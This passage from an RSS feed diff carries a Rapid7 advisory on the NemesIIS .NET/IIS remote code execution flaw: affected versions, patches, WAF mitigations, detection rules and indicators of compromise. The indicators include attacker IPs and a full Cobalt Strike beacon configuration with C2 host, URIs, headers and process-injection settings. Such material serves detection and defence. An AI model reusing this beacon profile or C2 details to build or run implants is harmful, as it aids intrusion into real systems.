38[.]33[.1]37[.]165/Swagger/Define/ver2/v4.01/cloud/XLNZ7 and GET requests to 38[.]33[.1]37[.]165/Swagger/Display/ver2/v9.26/cloud/2A8GE using the user agent Mozilla/5.0 (Windows; U; Windows NT 5.1; fr; rv:1.9.2) Gecko/20100115 Firefox/3.6. The full beacon configuration is available in the Indicators of Compromise (IOC) section of this blog post. Affected products Microsoft’s affected-product matrix includes the following .NET Framework branches, depending on the underlying Windows release: Microsoft .NET Framework 3.5 Microsoft .NET Framework 4.6.2, 4.7, 4.7.1, and 4.7.2 Microsoft .NET Framework 4.8 Microsoft .NET Framework 4.8.1 The supported operating systems listed by Microsoft include Windows 10 versions 1607, 1809, 21H2, and 22H2; Windows 11 versions 23H2, 24H2, 25H2, 26H1, and 26H2; and Windows Server 2016, 2019, 2022, and 2025. An affected .NET Framework version alone does not establish remote reachability; the application must use ASP.NET runtime compilation. Mitigation guidance Microsoft released security updates for CVE-2026-142748 on December 8. Organizations should install the applicable .NET Framework security update on affected Windows and Windows Server systems, then restart those systems. Organizations using third-party ASP.NET-based applications should also obtain an application version that includes the security fix where the vendor supplies one. The applicable update depends on the exact Windows release and installed .NET Framework combination. The following table summarizes Microsoft’s Windows Server update matrix: Windows Server release .NET Framework versions Security update Fixed builds Windows Server 2016 3.5 and 4.6.2/4.7/4.7.1/4.7.2 KB5134786 2.0.50727.8990 and 4.7.4152.0 Windows Server 2016 4.8 KB5137295 4.8.4813.0 Windows Server 2019 3.5 and 4.6.2/4.7/4.7.1/4.7.2 KB5137290 2.0.50727.9077 and 4.7.4152.0 Windows Server 2019 3.5 and 4.8 KB5137289 2.0.50727.9077 and 4.8.4813.0 Windows Server 2022 3.5 and 4.8 KB5137287 2.0.50727.9192 and 4.8.4813.0 Windows Server 2022 3.5 and 4.8.1 KB5137284 2.0.50727.9192 and 4.8.9366.0 Windows Server 2025 3.5 and 4.8.1 KB5137282 2.0.50727.9192 and 4.8.9366.0 Organizations should use Microsoft’s advisory to select updates for Windows client systems and any other affected combinations. Organizations unable to patch immediately should configure the custom rules in Microsoft’s Azure Web Application Firewall guidance for their Azure Front Door, Azure Application Gateway, or Application Gateway for Containers deployment. Select the instructions matching the service and ruleset version. These rules target known exploitation patterns and provide supplementary protection while security updates are deployed; they are not a substitute for patching. For the latest affected-product matrix, security updates, and remediation guidance, refer to Microsoft’s security advisory. Rapid7 customers Exposure Command, Vulnerability Management, and Nexpose Exposure Command, Vulnerability Management, and Nexpose customers can assess exposure to CVE-2026-142748 with authenticated vulnerability checks available in the December 8, 2026 content release. Intelligence Hub Customers leveraging Rapid7’s Intelligence Hub can access Suricata and Sigma detection rules for CVE-2026-142748. InsightIDR and Managed Detection and Response InsightIDR and Managed Detection and Response customers have existing detection coverage through Rapid7's expansive library of detection rules. Rapid7 recommends installing the Insight Agent on all applicable hosts to ensure visibility into suspicious processes and proper detection coverage. The following detection rules are deployed and alerting on activity related to exploitation: Webshell - Discovery and User Enumeration Webshell - Commands Launched by Webserver Webshell - IIS Spawns CMD For Reconnaissance Indicators of compromise IP addresses Threat actor source IP addresses: 38.107.226[.]234 23.166.88[.]228 68.168.29[.]23 67.220.7[.]79 23.166.88[.]28 38.114.120[.]119 38.91.106[.]108 38.75.137[.]171 68.168.29[.]21 23.166.88[.]129 169.197.142[.]15 67.220.73[.]34 38.143.66[.]60 67.220.85[.]202 68.164.5[.]119 38.91.107.[.]112 Cobalt Strike beacon C2: 38.33.137[.]165 Cobalt Strike config Beacon Version: Cobalt Strike 4.4 Payload Type: windows-beacon_http-reverse_http License ID: 987654321 [C2 & Network] Server: 38.33.137[.]165 Port: 21053 GET URI: /Swagger/Display/ver2/v9.26/cloud/2A8GE POST URI: /Swagger/Define/ver2/v4.01/cloud/XLNZ7 User-Agent: Mozilla/5.0 (Windows; U; Windows NT 5.1; fr; rv:1.9.2) Gecko/20100115 Firefox/3.6 Sleep / Jitter: 3000ms (18% jitter) Max Get Size: 16777854 Proxy Type: 2 (IE settings) [HTTP Traffic Artifacts] GET Headers: Accept: application/xhtml+xml, image/*, application/xml Accept-Language: sv-fi Accept-Encoding: gzip, * Cookie: 8VN_9UCLRGUJLNXY5V9DBPGQ9GRK18AKHEBY= POST Headers: Accept: application/json, application/xhtml+xml, application/xml Accept-Language: it Accept-Encoding: identity, br POST Parameter: _SAGVRQVD= [Host & Injection Behavior] SpawnTo (x64): %windir%\sysnative\werfault.exe SpawnTo (x86): %windir%\syswow64\svchost.exe -k wksvc Inject Perms: PAGE_READWRITE (initial) -> PAGE_EXECUTE_READ (final) Inject Method: NtMapViewOfSection + RtlUserThreadStart / LoadLibraryA Stage Cleanup: Enabled (bStageCleanup = 1) File hashes Wmdrb Sha256: 49802358d111c1e28a9919f50cc3e42f146381ec27bf3135c32035866ff3f377 Sha1: 184c24db0ae29cc0411c4e69675a94f40c16c224 MD5: 46c4c75c8187157b3ba1fdfa649a0ed0 Updates December 9, 2026: Initial publication. December 9, 2026: Added Intelligence Hub coverage. December 9, 2026: Added the Rapid7 observed exploitation and Indicators of compromise section, added InsightIDR and Managed Detection and Response coverage. December 9, 2026: Updated Overview section to reflect CVE addition to CISA KEV.]]></description>
-            <link>https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework</link>
-            <guid isPermaLink="false">https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework</guid>
-            <category><![CDATA[Rapid7]]></category>
-            <dc:creator><![CDATA[Rapid7]]></dc:creator>
-            <pubDate>Wed, 09 Dec 2026 10:44:57 GMT</pubDate>
-            <dc:source>Rapid7</dc:source>
-            <dc:date>2026-12-09</dc:date>
-        </item>
-        <item>
-            <title><![CDATA[Microsoft fixes boot issues caused by recent Windows updates]]></title>
-            <description><![CDATA[Microsoft has resolved a known issue that caused boot problems on systems with outdated PxHlpa64.sys drivers after installing Windows 11 updates released since October 2026…]]></description>
-            <link>https://www.bleepingcomputer.com/news/microsoft/microsoft-fixes-boot-issues-caused-by-recent-windows-updates/</link>
-            <guid isPermaLink="false">https://www.bleepingcomputer.com/news/microsoft/microsoft-fixes-boot-issues-caused-by-recent-windows-updates/</guid>
-            <category><![CDATA[Bleeping Computer]]></category>
-            <dc:creator><![CDATA[Bleeping Computer]]></dc:creator>
-            <pubDate>Wed, 09 Dec 2026 09:44:22 GMT</pubDate>
-            <dc:source>Bleeping Computer</dc:source>
-            <dc:date>2026-12-09</dc:date>
-        </item>
-        <item>
-            <title><![CDATA[December 2026 Patch Tuesday: 1,329 Flaws, Exchange Zero-Day Still Open]]></title>
-            <description><![CDATA[Microsoft’s December 2026 Patch Tuesday, released on December 8, fixes 1,329 vulnerabilities across Windows, Office, SQL Server, Exchange Server, SharePoint, .NET, Azure services and developer tools. The count sits below October’s record of 1,413 but above November’s 1,094, which keeps Microsoft’s monthly totals above 1,000 for a third month in a row. The release includes…]]></description>
-            <link>https://socradar.io/blog/december-2026-patch-tuesday/</link>
-            <guid isPermaLink="false">https://socradar.io/blog/december-2026-patch-tuesday/</guid>
-            <category><![CDATA[SOCRadar]]></category>
-            <dc:creator><![CDATA[SOCRadar]]></dc:creator>
-            <pubDate>Wed, 09 Dec 2026 09:24:52 GMT</pubDate>
-            <dc:source>SOCRadar</dc:source>
-            <dc:date>2026-12-09</dc:date>
-        </item>
-        <item>
-            <title><![CDATA[NemesIIS flaw exposes Microsoft IIS servers to zero-click attacks]]></title>
-            <description><![CDATA[A critical vulnerability dubbed NemesIIS (CVE-2026-142748) in Microsoft's Internet Information Services (IIS) web server and ASP.NET can be exploited with a single unauthenticated HTTP request to breach corporate applications built on them, from Exchange email to RD Web Access and Citrix remote access portals…]]></description>
-            <link>https://www.bleepingcomputer.com/news/security/nemesiis-flaw-exposes-microsoft-iis-servers-to-zero-click-attacks/</link>
-            <guid isPermaLink="false">https://www.bleepingcomputer.com/news/security/nemesiis-flaw-exposes-microsoft-iis-servers-to-zero-click-attacks/</guid>
-            <category><![CDATA[Bleeping Computer]]></category>
-            <dc:creator><![CDATA[Bleeping Computer]]></dc:creator>
-            <pubDate>Wed, 09 Dec 2026 09:00:37 GMT</pubDate>
-            <dc:source>Bleeping Computer</dc:source>
-            <dc:date>2026-12-09</dc:date>
-        </item>
-        <item>
-            <title><![CDATA[NemesIIS RCE (CVE-2026-142748) Exploited in IIS and ASP.NET: Everything You Need to Know]]></title>
-            <description><![CDATA[NemesIIS, tracked as CVE-2026-142748, is a pre-authentication Remote Code Execution (RCE) flaw in classic ASP.NET on the .NET Framework, reachable through Microsoft IIS. Microsoft rates it CVSS 9.8 and released fixes on December 8, 2026. A public proof of concept (PoC) is available, attackers have been exploiting the flaw at scale since December 9, and…]]></description>
-            <link>https://socradar.io/blog/nemesiis-iis-aspnet-rce-cve-2026-142748-patched/</link>
-            <guid isPermaLink="false">https://socradar.io/blog/nemesiis-iis-aspnet-rce-cve-2026-142748-patched/</guid>
-            <category><![CDATA[SOCRadar]]></category>
-            <dc:creator><![CDATA[SOCRadar]]></dc:creator>
-            <pubDate>Wed, 09 Dec 2026 08:43:55 GMT</pubDate>
-            <dc:source>SOCRadar</dc:source>
-            <dc:date>2026-12-09</dc:date>
-        </item>
-        <item>
-            <title><![CDATA[SAP patches max severity flaws in Commerce Cloud, API Gateway]]></title>
-            <description><![CDATA[SAP released its December security updates with patches for 24 vulnerabilities, including two maximum-severity issues affecting its Commerce Cloud software and Kyma API Gateway…]]></description>
-            <link>https://www.bleepingcomputer.com/news/security/sap-patches-max-severity-flaws-in-commerce-cloud-api-gateway/</link>
-            <guid isPermaLink="false">https://www.bleepingcomputer.com/news/security/sap-patches-max-severity-flaws-in-commerce-cloud-api-gateway/</guid>
-            <category><![CDATA[Bleeping Computer]]></category>
-            <dc:creator><![CDATA[Bleeping Computer]]></dc:creator>
-            <pubDate>Wed, 09 Dec 2026 08:25:38 GMT</pubDate>
-            <dc:source>Bleeping Computer</dc:source>
             <dc:date>2026-12-09</dc:date>
         </item>
     </channel>
